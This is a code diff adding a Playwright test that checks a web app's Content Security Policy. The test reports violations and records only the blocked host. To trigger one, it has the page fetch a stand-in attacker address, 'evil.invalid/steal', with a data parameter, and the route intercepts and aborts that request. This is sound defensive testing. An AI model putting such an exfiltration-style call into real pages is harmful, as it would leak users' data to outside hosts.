@@ -43,3 +43,16 @@ test('사용 집계 API: DB가 없으면 받기만 하고, 합계 보기는 토�
   expect(r.status()).toBe(204);
   expect((await request.get('/api/usage')).status()).toBe(404);
 });
+
+test('보안 규칙(CSP): 우리 화면은 걸리지 않고, 모르는 곳을 부르면 호스트만 집계에 남긴다', async ({ page }) => {
+  const sent = await collect(page);
+  for (const path of ['/map', '/decide', '/login', '/']) {
+    await page.goto(path);
+    await page.waitForTimeout(400);
+  }
+  await page.locator('[data-ready]').waitFor({ state: 'attached' });
+  expect(sent.filter((x) => x.label.startsWith('csp:'))).toEqual([]);
+  await page.route('https://evil.invalid/**', (r) => r.abort()); // 실제로 나가지 않게
+  await page.evaluate(() => fetch('https://evil.invalid/steal?cash=77777').catch(() => {}));
+  await expect.poll(() => sent.filter((x) => x.label.startsWith('csp:'))).toEqual([{ kind: 'error', page: '/', label: 'csp: connect-src evil.invalid' }]);
+});
